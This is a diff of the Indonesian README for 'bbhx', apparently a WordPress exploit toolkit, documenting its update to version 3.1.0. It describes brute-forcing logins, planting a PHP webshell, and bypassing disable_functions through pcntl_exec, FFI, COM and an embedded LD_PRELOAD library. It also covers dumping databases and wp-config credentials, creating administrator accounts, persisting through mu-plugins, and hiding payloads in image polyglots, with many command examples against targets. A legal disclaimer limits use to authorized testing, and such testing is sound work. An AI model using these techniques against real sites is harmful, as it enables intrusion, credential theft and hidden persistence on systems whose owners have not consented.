@@ -1,11 +1,11 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `3.0.0`
+**Versi:** `3.1.0`
 **Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.0.1 (wp2shell, MySQL/MariaDB) & WordPress 7.2 (lab plugin, SQLite)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command / panel web
 
-`bbhx` itu tool CLI buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP (`?bbhx=<command>`; sejak **v3.0.0** shell-nya = **bbhx shell v3**: exec engine + bypass `disable_functions` (FFI/COM) + file manager + DB/dump + PHP eval + aksi WP (`wpadmin`/`wpplugins`/`wpcli`) + panel web ber-kunci `?bbhx=panel&k=<key>`, plus action `upgrade` buat naikin shell lama ke v3) → eksekusi command di server. Sejak **v2.5.0** kodenya di-split: `bbhx.php` cuma entry point (args + dispatch), logic-nya pecah jadi module-module di folder `lib/` biar gak pusing baca satu file raksasa.
+`bbhx` itu tool CLI buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP (`?bbhx=<command>`; sejak **v3.1.0** shell-nya = **bbhx shell v4**: exec engine + bypass `disable_functions` (pcntl_exec/FFI/COM/LD_PRELOAD) + file manager + DB/dump + PHP eval + aksi WP lengkap (`wpadmin`/`wpplugins`/`wpplugin`/`wpthemes`/`wpposts`/`wppost`/`wpusers`/`wpuserdel`/`wpconfig`/`wpcli`) + panel web ber-kunci `?bbhx=panel&k=<key>` dengan tab WordPress, plus action `upgrade` buat naikin shell lama ke v4) → eksekusi command di server. Sejak **v2.5.0** kodenya di-split: `bbhx.php` cuma entry point (args + dispatch), logic-nya pecah jadi module-module di folder `lib/` biar gak pusing baca satu file raksasa.
 
 > ⚠️ **Disclaimer legal**
 > Tool ini cuma buat **edukasi** dan **pengujian ke sistem yang lo punya sendiri atau yang lo punya izin tertulis buat dites** (lab lokal, CTF, bug bounty dengan scope jelas, atau engagement pentest resmi).
@@ -23,7 +23,30 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v3.0.0 (rilis terakhir) — webshell v3: panel ber-kunci, bypass disable_functions (FFI/COM), aksi WP (wpadmin/wpplugins/wpcli/dump) + upgrade shell lama
+### v3.1.0 (rilis terakhir) — shell v4: bypass pcntl/LD_PRELOAD, aksi WP lanjutan (theme/plugin/post/user/wp-config), panel tab WordPress + CLI wp-actions
+
+- **Payload webshell naik ke bbhx shell v4** (`lib/shell.php:shell_code($key = null)`, ~74 KB, PHP 7.2+, tetap kompatibel `?bbhx=<command>`):
+  - **Bypass `disable_functions` diperluas** — urutan engine sekarang: `shell_exec → exec → system → passthru → popen → proc_open → pcntl_exec → FFI → COM → LD_PRELOAD`.
+    - **pcntl_exec**: kalau `pcntl_fork`/`pcntl_exec`/`pcntl_waitpid` ada & gak di-disable (CLI/FPM Linux) → fork, child `pcntl_exec('/bin/sh', ['-c', cmd > out 2>&1])`, parent `pcntl_waitpid` lalu baca file temp `.bbhx-<hex>.out` (gagal → exit 127 / `SIGKILL`).
+    - **LD_PRELOAD** (engine terakhir, Linux x86_64 glibc): `.so` kecil (~14 KB) di-embed gzip+base64 di payload (`lib/shell-ldpreload.b64`, sumber `lib/shell-ldpreload.c`, placeholder `__BBHX_LDP__` diganti waktu `shell_code()`). Payload tulis `.bbhx-<hex>.so` ke temp, set env `LD_PRELOAD`/`BBHX_CMD`/`BBHX_OUT`, trigger `mail()` (fallback `error_log(..., 1, ...)`) → child `sendmail_path` memuat `.so` → constructor `fork()` + child `execl /bin/sh -c "$BBHX_CMD"` dengan stdout/stderr ke `BBHX_OUT` → payload baca output → restore env + hapus `.so`. Syarat: Linux glibc, `mail()`/`error_log()` + `putenv()` tidak di-disable, zlib ada, `sendmail_path` nunjuk binary yang ada. Kalau file output gak kebentuk → dianggap gagal (jujur, lanjut pesan "semua exec function disabled").
+    - `info` nambah `shell_version: 4`, `bypass: {pcntl_exec, ffi, com, ld_preload}`, `ext.pcntl`, `ext.ld_preload` (di samping `ext.ffi`/`ext.com`/`ext.proc_open` dkk).
+  - **Aksi WP lanjutan** (semua via `bbhx_s_wp_load()`; tanpa WordPress → error JSON jujur `wp-load.php tidak ketemu / gagal load WordPress`):
+    - `wpthemes` → `{ok, current, count, items:[{slug, name, version, active}]}`.
+    - `wpplugin&op=activate|deactivate|delete&file=<plugin>` / `op=upload&zip=<base64>`: activate (`activate_plugin()`, WP_Error `unexpected_output` tapi plugin aktif → tetap ok + `warning`); deactivate; delete = deactivate dulu lalu hapus file/folder di `WP_PLUGIN_DIR` (validasi realpath di dalam plugin dir); upload = decode zip → extract (`ZipArchive`, skip `..`/absolute) fallback `WP_Filesystem()` + `unzip_file()` → `{ok, op, dir, files, note}`.
+    - `wpposts[&type=post|page|attachment|any][&status=any|...][&n=50][&q=]` → `{ok, count, items:[{id, title, type, status, date, author, url}]}` (maks 200).
+    - `wppost&op=create|update|delete[&id=][&title=][&content=][&status=publish][&type=post][&force=1]` → `wp_insert_post`/`wp_update_post`/`wp_delete_post` (default force; `force=0` → trash).
+    - `wpusers` → `{ok, count, items:[{id, login, email, roles, registered}]}` (maks 200).
+    - `wpuserdel&login=|&id=[&reassign=]` → `wp_delete_user($uid, $reassign ?: null)`; login/ID harus ada; reassign harus user valid.
+    - `wpconfig` (GET) → `{ok, path, writable, bytes, backup, table_prefix, defines:{...string defines...}}`; `wpconfig&set=KEY&val=VAL` → replace `define('KEY', ...)` yang ada atau sisipkan sebelum komentar `stop editing` / sebelum `require ... wp-settings.php` / akhir file (nilai di-escape kutip+backslash), backup sekali ke `wp-config.php.bbhx-bak`, `opcache_invalidate` → `{ok, path, key, action:replaced|added, backup}`; `wpconfig&restore=1` → copy balik `.bbhx-bak` lalu hapus backup → `{ok, path, restored_from}`.
+  - **Panel**: tab baru **WordPress** (Users / Plugins / Themes / Posts / wp-config; aksi `wpusers`/`wpuserdel`/`wpplugins`/`wpplugin`/`wpthemes`/`wpposts`/`wppost`/`wpconfig` semua lewat `U(q)` → ikut `k`). Header info nampilin `sh v4 <engine>`; `var K='<key>'` dan `<title>bbhx panel</title>` tetap.
+- **CLI baru** (`bbhx.php`, `lib/commands.php`):
+  - `wpthemes`, `wpposts [--type T] [--status S] [--limit N] [--search Q]`, `wppost --op create|update|delete [--id N] [--title T] [--content C|--local FILE] [--status S] [--type T]`, `wpplugin --op activate|deactivate|delete|upload [--plugin FILE] [--local ZIP]`, `wpusers`, `wpuserdel --wp-user LOGIN | --id N [--reassign ID]`, `wpconfig [--set NAMA=NILAI] [--restore]`.
+  - `upgrade` target sekarang **shell v4** (dari v1/v2/v3; `--force` tulis ulang v4 + kunci baru); pesan "sudah v4". Semua pesan shell v3 → v4; state `sv = 4`.
+  - Opsi baru: `--op`, `--plugin`, `--type`, `--status`, `--limit`, `--search`, `--title`, `--content`, `--id`, `--reassign`, `--set`, `--restore` (`--local` dipakai ulang buat upload zip plugin / konten post dari file).
+- **Selftest** 42 cek hijau: cek `shell_code` v4 (kunci, placeholder `__BBHX_KEY__`/`__BBHX_LDP__` hilang, blob `.so` tertanam, `pcntl_exec`/`bbhx_s_exec_ldpreload`, aksi WP + fungsi wpconfig/wpplugin/wppost, tab WordPress + `U('wpusers')`/`U('wpconfig')`), `shell_stamp` sv=4, runtime `info` (`shell_version=4`, `bypass`), runtime `wpconfig` di `wp-config.php` palsu (get defines, set tambah + escape kutip `a'b`, set replace `DB_NAME`, backup, restore byte-identik, backup terhapus), aksi WP tanpa WordPress → error jujur.
+- **Tes lab** (WordPress 7.0.1 + MariaDB, Apache 8081; state lama shell v3): `upgrade` in-place v3 → v4 OK (`shell v4 aktif (exec_engine=shell_exec)`), state `sv=4` + kunci baru; `info` nampilin `shell: v4 | exec_engine=shell_exec | panel_key=ya | bypass=-` (Windows: `ld_preload/pcntl` false); `panel` HTML memuat tab WordPress (`data-t="wp"`, `U('wpusers')`, `U('wpposts')`, `U('wpplugin')`, `U('wpconfig')`); `upgrade` lagi → "sudah v4"; `wpthemes` (twentytwentyfive aktif, 3 theme); `wpusers` (4 user); `wpposts --type any` (3 item); `wppost create` → #29 draft → `wpposts --search "BBHX Test"` ketemu → `update` publish → `delete` force; `wpconfig` get (15 define) → `--set BBHX_TEST_FLAG=abc123` (added, backup) → `--set ...=def456` (replaced, tetap 1 define) → `--restore` (file asli balik, `.bbhx-bak` hilang); `wpplugin activate/deactivate hello.php` OK; `wpplugin upload` zip dummy `bbhxdummy` → `activate` → `delete` (folder hilang, `wpplugins` balik 2); `wpadmin bbhx_delme` → `wpuserdel --wp-user bbhx_delme --reassign 1` OK → user hilang. **Belum dites**: pcntl_exec & LD_PRELOAD end-to-end via PHP di Linux (di mesin tes gak ada pcntl/ffi/com; `.so` LD_PRELOAD sudah dites terpisah di WSL: `LD_PRELOAD=... /bin/true` dengan `BBHX_CMD` → output benar, roundtrip base64→gunzip byte-identik; trigger `mail()` PHP belum), `wpplugin` zip dengan struktur aneh (symlink/zip bomb), multisite, `wpconfig` di file read-only.
+
+### v3.0.0 — webshell v3: panel ber-kunci, bypass disable_functions (FFI/COM), aksi WP (wpadmin/wpplugins/wpcli/dump) + upgrade shell lama
 
 - **Payload webshell naik ke bbhx shell v3** (`lib/shell.php:shell_code($key = null)`, single-file ~45 KB, PHP 7.2+, tetap kompatibel `?bbhx=<command>`):
   - **Kunci panel** (`BBHX_KEY`): `panel` sekarang wajib `&k=<key>` (`hash_equals`; kosong/salah → `403 Forbidden`). Kunci random `k<16hex>` di-generate per proses (`shell_key()`), ditanam di payload saat install/upgrade (plugin zip, editor snippet, polyglot, `upgrade`), dan disimpan di state `shell.key` + `shell.sv = 3` (`shell_stamp()`). `?bbhx=<cmd>` mentah dan aksi lain tetap **tanpa kunci** (kompatibel; level keamanannya sama dengan raw command). Kunci cuma penghalang panel di browser — bukan autentikasi kuat (kunci ada di isi file payload).
@@ -303,19 +326,26 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `brute` | Brute force login via `xmlrpc.php` multicall (fallback `wp-login.php`). Butuh `-U` / `-P` (kalau gak diisi: user `admin` + password umum bawaan). |
 | `shell` | Cari & pasang webshell: plugin unauth dulu, kalau gagal baru login + upload/editor. |
 | `cmd` | Jalanin command lewat webshell (dari cache state, `--shell-url`, atau cari shell baru otomatis); `--cwd DIR` buat working dir. |
-| `panel` | Cek panel shell v3 (`?bbhx=panel&k=<key>`) hidup lalu cetak URL panel web ber-kunci (terminal, files, database, PHP, info); kunci diambil dari `--key` / state. |
-| `info` | Info server + `wp-config.php` lewat shell v3 (`?bbhx=info`): PHP/SAPI/OS, user, ekstensi, disable_functions, exec_engine, DB, WP version, versi shell. |
-| `ls` | Listing folder remote (`--dir DIR`, default cwd shell) lewat shell v2/v3. |
+| `panel` | Cek panel shell v4 (`?bbhx=panel&k=<key>`) hidup lalu cetak URL panel web ber-kunci (terminal, files, database, PHP, WordPress, info); kunci diambil dari `--key` / state. |
+| `info` | Info server + `wp-config.php` lewat shell v4 (`?bbhx=info`): PHP/SAPI/OS, user, ekstensi, disable_functions, exec_engine, bypass, DB, WP version, versi shell. |
+| `ls` | Listing folder remote (`--dir DIR`, default cwd shell) lewat shell v2/v3/v4. |
 | `pull` | Download file remote ke lokal: `--remote PATH [--out FILE]`. |
 | `push` | Upload file lokal ke remote (multipart): `--local FILE [--remote PATH]`. |
 | `sql` | Query DB target via `wp-config.php` (`--sql "SELECT ..."`); SELECT dicetak tabel, exec → affected/insert_id. |
-| `dump` | Dump database ke file SQL lokal lewat shell v3: `[--tables a,b] [--out FILE]` (default `bbhx_dump_<host>.sql`). |
-| `wpadmin` | Bikin user WordPress (default administrator) lewat shell v3: `[--wp-user U] [--wp-pass P] [--wp-email E] [--wp-role R]`; tanpa opsi = kredensial acak. |
-| `wpplugins` | Daftar plugin WP + versi + status aktif (`get_plugins()`) lewat shell v3. |
-| `wpcli` | Jalanin WP-CLI di target lewat shell v3: `--cmd "plugin list"`. |
-| `upgrade` | Upgrade shell lama di target (v2 → v3, atau `--force` tulis ulang v3) di tempat + kunci panel baru; fallback file baru kalau in-place gagal. |
+| `dump` | Dump database ke file SQL lokal lewat shell v4: `[--tables a,b] [--out FILE]` (default `bbhx_dump_<host>.sql`). |
+| `wpadmin` | Bikin user WordPress (default administrator) lewat shell v4: `[--wp-user U] [--wp-pass P] [--wp-email E] [--wp-role R]`; tanpa opsi = kredensial acak. |
+| `wpusers` | Daftar user WP + role (lewat shell v4 `wpusers`): id, login, email, roles, registered. |
+| `wpuserdel` | Hapus user WP lewat shell v4: `--wp-user LOGIN` atau `--id N` `[--reassign ID]` (default konten ikut dihapus). |
+| `wpplugins` | Daftar plugin WP + versi + status aktif (`get_plugins()`) lewat shell v4. |
+| `wpplugin` | Aktif/nonaktif/hapus/upload plugin lewat shell v4: `--op activate\|deactivate\|delete\|upload` `[--plugin FILE]` `[--local ZIP]`. |
+| `wpthemes` | Daftar theme WP + theme aktif lewat shell v4. |
+| `wpposts` | Daftar post/page/media WP lewat shell v4: `[--type post\|page\|attachment\|any]` `[--status any]` `[--limit N]` `[--search Q]`. |
+| `wppost` | Bikin/ubah/hapus post WP lewat shell v4: `--op create\|update\|delete` `[--id N]` `[--title T]` `[--content C\|--local FILE]` `[--status publish]` `[--type post]`. |
+| `wpconfig` | Lihat/ubah define `wp-config.php` lewat shell v4: tanpa opsi = tampil; `--set NAMA=NILAI` (backup `.bbhx-bak` sekali); `--restore` (balikin dari backup). |
+| `wpcli` | Jalanin WP-CLI di target lewat shell v4: `--cmd "plugin list"`. |
+| `upgrade` | Upgrade shell lama di target (v1/v2/v3 → v4, atau `--force` tulis ulang v4 + kunci panel baru); fallback file baru kalau in-place gagal. |
 | `exploit` | `scan` + `shell` sekaligus. |
-| `selftest` | Tes internal tool (gak butuh `-u`): version compare, parser multicall, lint shell & snippet, builder shell v3 (kunci + runtime 403/HTML), generator zip, sinkronisasi DB. |
+| `selftest` | Tes internal tool (gak butuh `-u`): version compare, parser multicall, lint shell & snippet, builder shell v4 (kunci + bypass + aksi WP + runtime 403/HTML/wpconfig), generator zip, sinkronisasi DB. |
 
 ---
 
@@ -332,15 +362,27 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `--sql QUERY` | Query SQL buat action `sql`. |
 | `--dir DIR` | Folder remote buat action `ls` (default: cwd shell). |
 | `--remote PATH` | Path file remote: sumber buat `pull`, tujuan buat `push`. |
-| `--local FILE` | File lokal buat action `push`. |
+| `--local FILE` | File lokal buat action `push`; sumber zip buat `wpplugin --op upload`; sumber konten buat `wppost` (`--content` gak diisi). |
 | `--out FILE` | File lokal hasil `pull` (default: nama file remote) atau `dump` (default: `bbhx_dump_<host>.sql`). |
 | `--tables a,b` | Subset tabel buat action `dump` (default: semua tabel). |
-| `--key KEY` | Kunci panel shell v3 (`k`) kalau gak ada di state (mis. pakai `--shell-url` tanpa state). |
-| `--force` | Action `upgrade`: tulis ulang walau sudah v3 (kunci panel baru). |
-| `--wp-user LOGIN` | Action `wpadmin`: login user baru (default acak `bbhx_<6hex>`). |
+| `--key KEY` | Kunci panel shell v3/v4 (`k`) kalau gak ada di state (mis. pakai `--shell-url` tanpa state). |
+| `--force` | Action `upgrade`: tulis ulang walau sudah v4 (kunci panel baru). |
+| `--wp-user LOGIN` | Action `wpadmin`/`wpuserdel`: login user. |
 | `--wp-pass PASS` | Action `wpadmin`: password (default acak 16 hex). |
 | `--wp-email EMAIL` | Action `wpadmin`: email (default `<login>@<host>.local`). |
 | `--wp-role ROLE` | Action `wpadmin`: role (default `administrator`). |
+| `--op OP` | `wpplugin`: `activate\|deactivate\|delete\|upload`; `wppost`: `create\|update\|delete`. |
+| `--plugin FILE` | `wpplugin`: file relatif terhadap `wp-content/plugins` (lihat `wpplugins`), mis. `hello.php`. |
+| `--type T` | `wpposts`/`wppost`: post_type (`post\|page\|attachment\|any`; default `post`). |
+| `--status S` | `wpposts`/`wppost`: status (default `wpposts`: `any`; `wppost create`: `publish`). |
+| `--limit N` | `wpposts`: jumlah maks (default 50). |
+| `--search Q` | `wpposts`: cari judul/konten. |
+| `--title T` | `wppost`: judul. |
+| `--content C` | `wppost`: konten (atau `--local FILE`). |
+| `--id N` | `wppost` update/delete atau `wpuserdel`: ID. |
+| `--reassign ID` | `wpuserdel`: pindahkan konten ke user ID (default konten ikut dihapus). |
+| `--set NAMA=NILAI` | `wpconfig`: ganti/tambah `define()` (backup `.bbhx-bak` sekali). |
+| `--restore` | `wpconfig`: balikin `wp-config.php` dari backup `.bbhx-bak`. |
 | `--shell-name N` | Nama file webshell (default `bbhx.php`). |
 | `--shell-url URL` | Paksa pakai shell tertentu (skip cache / pencarian). |
 | `--timeout N` | Timeout HTTP per request, detik (default 20). |
@@ -396,7 +438,7 @@ php bbhx.php -u http://target.local cmd --cmd "id; uname -a"
 # pakai shell yang udah ketemu manual
 php bbhx.php -u http://target.local cmd --shell-url "http://target.local/wp-content/uploads/simple-file-list/bbhxabc123.php" --cmd "ls -la"
 
-# shell v3: panel ber-kunci + info + file manager + DB/dump + aksi WP (butuh payload v3; shell lama -> upgrade / pasang ulang)
+# shell v4: panel ber-kunci + info + file manager + DB/dump + aksi WP lengkap (butuh payload v4; shell lama -> upgrade / pasang ulang)
 php bbhx.php -u http://target.local panel
 php bbhx.php -u http://target.local info
 php bbhx.php -u http://target.local ls --dir /var/www/html/wp-content
@@ -407,9 +449,20 @@ php bbhx.php -u http://target.local cmd --cmd "id" --cwd /var/www/html
 php bbhx.php -u http://target.local dump --out db.sql
 php bbhx.php -u http://target.local dump --tables wp_users,wp_usermeta --out users.sql
 php bbhx.php -u http://target.local wpadmin --wp-user bbhx_admin --wp-pass 'S3cret!pass'
+php bbhx.php -u http://target.local wpusers
+php bbhx.php -u http://target.local wpuserdel --wp-user bbhx_admin --reassign 1
 php bbhx.php -u http://target.local wpplugins
+php bbhx.php -u http://target.local wpplugin --op activate --plugin hello.php
+php bbhx.php -u http://target.local wpplugin --op upload --local my-plugin.zip
+php bbhx.php -u http://target.local wpthemes
+php bbhx.php -u http://target.local wpposts --type page --status any --limit 20
+php bbhx.php -u http://target.local wppost --op create --title "Hello" --content "isi" --status draft
+php bbhx.php -u http://target.local wppost --op delete --id 42
+php bbhx.php -u http://target.local wpconfig
+php bbhx.php -u http://target.local wpconfig --set WP_DEBUG=false
+php bbhx.php -u http://target.local wpconfig --restore
 php bbhx.php -u http://target.local wpcli --cmd "plugin list"
-php bbhx.php -u http://target.local upgrade            # shell v2 di target -> v3 (kunci baru, state ikut diupdate)
+php bbhx.php -u http://target.local upgrade            # shell lama di target -> v4 (kunci baru, state ikut diupdate)
 php bbhx.php -u http://target.local panel --key k1234abcd5678ef90   # kalau URL shell gak ada di state
 
 # ActivityPub (CVE-2026-131965): payload server otomatis (bbhx nyalain php -S di port 8080/80)
@@ -652,15 +705,15 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 
 ---
 
-## Webshell yang dipakai (bbhx shell v3)
+## Webshell yang dipakai (bbhx shell v4)
 
-- **Handler lama tetap jalan:** `?bbhx=<command>` (GET atau POST) → plain text, **tanpa kunci**. Fallback eksekusi: `shell_exec` → `exec` → `system` → `passthru` → `popen` → `proc_open` → **FFI** (`_popen` msvcrt di Windows / `popen` libc di Linux, kalau ekstensi `ffi` aktif & `ffi.enable` bukan false/0/off) → **COM** (`WScript.Shell`, Windows + `com_dotnet`) — fungsi yang ada di `disable_functions` di-skip. Tambah `&cwd=<dir>` buat working dir.
+- **Handler lama tetap jalan:** `?bbhx=<command>` (GET atau POST) → plain text, **tanpa kunci**. Fallback eksekusi: `shell_exec` → `exec` → `system` → `passthru` → `popen` → `proc_open` → **pcntl_exec** (Linux + ekstensi pcntl aktif, `pcntl_fork`/`pcntl_exec`/`pcntl_waitpid` gak di-disable → fork + `pcntl_exec('/bin/sh', ['-c', cmd])`, output lewat file temp) → **FFI** (`_popen` msvcrt di Windows / `popen` libc di Linux, kalau ekstensi `ffi` aktif & `ffi.enable` bukan false/0/off) → **COM** (`WScript.Shell`, Windows + `com_dotnet`) → **LD_PRELOAD** (Linux x86_64 glibc: `.so` embedded di payload ditulis ke temp, env `LD_PRELOAD`/`BBHX_CMD`/`BBHX_OUT`, trigger `mail()`/`error_log(..., 1, ...)` → child `sendmail_path` memuat `.so` → constructor `fork` + `execl /bin/sh -c` → output dibaca dari `BBHX_OUT`). Fungsi yang ada di `disable_functions` di-skip. Tambah `&cwd=<dir>` buat working dir.
 - **Kunci panel (`k`)**: `panel` wajib `&k=<BBHX_KEY>` (`hash_equals`; kosong/salah → `403 Forbidden`). Kunci `k<16hex>` random dari `shell_key()` ditanam di payload (konstanta `BBHX_KEY`) waktu install/upgrade dan disimpan di state `shell.key`; payload tanpa kunci (`BBHX_KEY = ''`, mis. `shell_code('')`) = panel terbuka (perilaku lama). **Bukan auth kuat**: kunci ada di isi file payload; aksi lain (`?bbhx=ls&f=...`, `?bbhx=wpadmin`, raw cmd) tetap gak pakai kunci.
-- **Aksi bawaan** (shell v3; param GET/POST — `bbhx=<aksi>&...`; `panel` juga butuh `k`):
+- **Aksi bawaan** (shell v4; param GET/POST — `bbhx=<aksi>&...`; `panel` juga butuh `k`):
   | Aksi | Param | Hasil |
   |---|---|---|
-  | `panel` | `k` | HTML UI inline ber-kunci: Terminal, Files (browse/edit/upload/download/rm/mkdir), Database (query + tabel), PHP eval, Info + tombol Persist / Self-destruct; JS `U(q)` nempel `&k=` |
-  | `info` | – | JSON `{ok, info:{php, sapi, os, uname, user, cwd, doc_root, server, self, self_url, shell_version, key_required, exec_engine, disable_functions, open_basedir, memory_limit, max_execution_time, upload_max_filesize, post_max_size, free_space, total_space, ext:{mysqli, pdo_mysql, curl, openssl, gd, zip, posix, proc_open, ffi, com, wp_cli_phar, ...}, wp_config, db_name, db_user, db_pass, db_host, table_prefix, wp_version}}` |
+  | `panel` | `k` | HTML UI inline ber-kunci: Terminal, Files (browse/edit/upload/download/rm/mkdir), Database (query + tabel), PHP eval, **WordPress** (Users/Plugins/Themes/Posts/wp-config), Info + tombol Persist / Self-destruct; JS `U(q)` nempel `&k=` |
+  | `info` | – | JSON `{ok, info:{php, sapi, os, uname, user, cwd, doc_root, server, self, self_url, shell_version, key_required, exec_engine, bypass:{pcntl_exec, ffi, com, ld_preload}, disable_functions, open_basedir, memory_limit, max_execution_time, upload_max_filesize, post_max_size, free_space, total_space, ext:{mysqli, pdo_mysql, curl, openssl, gd, zip, posix, proc_open, ffi, com, pcntl, ld_preload, wp_cli_phar, ...}, wp_config, db_name, db_user, db_pass, db_host, table_prefix, wp_version}}` |
   | `ls` | `d` | JSON listing (`items[]`: name, path, type, size, mtime, perm, writable; `parent`, `dir`) |
   | `find` | `d`, `q` | JSON cari file rekursif (wildcard `*`/`?` atau substring; maks 200, depth 8) |
   | `read` | `f`, `b64` | isi file mentah (maks 4 MB; `b64=1` → base64) |
@@ -675,29 +728,37 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
   | `dump` | `t` | dump SQL semua tabel / subset `t=a,b` (CREATE TABLE + INSERT; error → JSON 500) |
   | `wpadmin` | `u`, `p`, `e`, `role` | bikin user via `wp_insert_user` → `{ok, id, user_login, user_email, roles}` |
   | `wpplugins` | – | `{ok, count, items:[{file, name, version, active}]}` |
+  | `wpplugin` | `op`, `file` / `zip` | `op=activate\|deactivate\|delete` (`file` relatif thd `wp-content/plugins`) atau `upload` (`zip` base64) → `{ok, op, plugin/dir, active/files, warning?, note?}` |
+  | `wpthemes` | – | `{ok, current, count, items:[{slug, name, version, active}]}` |
+  | `wpposts` | `type`, `status`, `n`, `q` | `{ok, count, items:[{id, title, type, status, date, author, url}]}` |
+  | `wppost` | `op`, `id`, `title`, `content`, `status`, `type`, `force` | `op=create\|update` → `{ok, id, url, ...}`; `delete` → `{ok, id, force}` |
+  | `wpusers` | – | `{ok, count, items:[{id, login, email, roles, registered}]}` |
+  | `wpuserdel` | `login` / `id`, `reassign` | `{ok, id, login, reassign}` (reassign kosong → konten ikut dihapus) |
+  | `wpconfig` | – / `set`+`val` / `restore=1` | get: `{ok, path, writable, backup, table_prefix, defines}`; set: `{ok, key, action:replaced\|added, backup}`; restore: `{ok, restored_from}` |
   | `wpcli` | `c` | jalanin `wp`/`php wp-cli.phar --path=<ABSPATH> <args>` → `{ok, cmd, output}` |
   | `php` / `eval` | `c` | eval kode PHP (base64 atau mentah), output ditangkap, error → `[bbhx] eval error: ...` |
   | `persist` | `f` | copy payload ini ke path `f` (default `wp-content/mu-plugins/bbhx-persist.php`) — versi + kunci ikut kebawa |
   | `selfdestruct` | `confirm=1` | hapus file shell ini (tanpa `confirm=1` → error JSON) |
   | `cmd` | `c`, `cwd` | jalankan command → plain text (dipakai panel terminal) |
-- **Upgrade**: `upgrade` nulis payload v3 (kunci baru) ke file shell sendiri lewat `write` → verify `shell_version=3`; fallback file `bbhx-<8hex>.php` di folder yang sama kalau in-place gagal. In-place nimpa file → kalau shell-nya file plugin, header plugin ikut hilang (gak muncul di `get_plugins`).
-- **Plugin zip upload** (`bbhxshell/bbhxshell.php`): file PHP valid dengan header plugin `Plugin Name: BBHX Shell` / `Version: 2.0` + payload shell v3 (tanpa tag `<?php` kedua; kunci dari `shell_key()`).
-- **Editor** (theme/plugin): snippet = `editor_inline_snippet()` (shell v3 tanpa `<?php`, diawali `if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) { ... exit; }`), disisipkan `inject_snippet()` setelah `<?php` (setelah `declare(...)` kalau ada). Tetap jalan walau file aslinya punya guard `defined('ABSPATH') || exit;`; kalau file gak punya `<?php` sama sekali, snippet ditambahin sebagai blok `<?php ... ?>` di akhir.
-- **Polyglot** (ActivityPub, GravityForms, WP Rocket): `ap_tail_code()` = `shell_code() . "\n?>\n"` ditempel di ekor gambar/asset; prefix biner dibuang `ob_end_clean()` (best effort — kalau output buffering target mati, prefix bisa ikut ke output).
-- **Shell lama (cache lama)**: shell v1 cuma `?bbhx=<command>`; shell v2 jalan untuk raw cmd + aksi v2 tapi `panel` tanpa kunci (v2 gak punya `BBHX_KEY`), `info` belum ada `shell_version`/`exec_engine`, aksi `dump`/`wpadmin`/`wpplugins`/`wpcli` gagal jujur → `upgrade` (v2) atau pasang ulang `shell`/`exploit` (v1).
+- **Upgrade**: `upgrade` nulis payload v4 (kunci baru) ke file shell sendiri lewat `write` → verify `shell_version=4`; fallback file `bbhx-<8hex>.php` di folder yang sama kalau in-place gagal. Bisa dari v1/v2/v3 (shell v1 tanpa `info` gak bisa di-upgrade lewat write). In-place nimpa file → kalau shell-nya file plugin, header plugin ikut hilang (gak muncul di `get_plugins`).
+- **Plugin zip upload** (`bbhxshell/bbhxshell.php`): file PHP valid dengan header plugin `Plugin Name: BBHX Shell` / `Version: 2.0` + payload shell v4 (tanpa tag `<?php` kedua; kunci dari `shell_key()`).
+- **Editor** (theme/plugin): snippet = `editor_inline_snippet()` (shell v4 tanpa `<?php`, diawali `if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) { ... exit; }`), disisipkan `inject_snippet()` setelah `<?php` (setelah `declare(...)` kalau ada). Tetap jalan walau file aslinya punya guard `defined('ABSPATH') || exit;`; kalau file gak punya `<?php` sama sekali, snippet ditambahin sebagai blok `<?php ... ?>` di akhir.
+- **Polyglot** (ActivityPub, GravityForms, WP Rocket): `ap_tail_code()` = `shell_code() . "\n?>\n"` ditempel di ekor gambar/asset (otomatis payload v4); prefix biner dibuang `ob_end_clean()` (best effort — kalau output buffering target mati, prefix bisa ikut ke output).
+- **LD_PRELOAD blob**: `lib/shell-ldpreload.b64` (2632 char, `.so` x86_64 glibc ~14 KB gzip+base64, di-build dari `lib/shell-ldpreload.c` di WSL: `gcc -shared -fPIC -Os -s -Wl,--build-id=none`, `gzip -9 -n | base64 -w0`); `shell_code()` mengganti placeholder `__BBHX_LDP__` dengan blob itu (`shell_ldpreload_b64()`).
+- **Shell lama (cache lama)**: shell v1 cuma `?bbhx=<command>`; shell v2 jalan untuk raw cmd + aksi v2 tapi `panel` tanpa kunci, `info` belum ada `shell_version`/`exec_engine`; shell v3 jalan untuk aksi v3 tapi `pcntl_exec`/`LD_PRELOAD` dan aksi WP lanjutan (`wpthemes`/`wpplugin`/`wpposts`/`wppost`/`wpusers`/`wpuserdel`/`wpconfig`) gagal jujur → `upgrade` atau pasang ulang `shell`/`exploit`.
 
 ---
 
 ## Output JSON (`--json`)
 
 - Stdout cuma JSON valid; pesan debug (`--debug`) ke stderr.
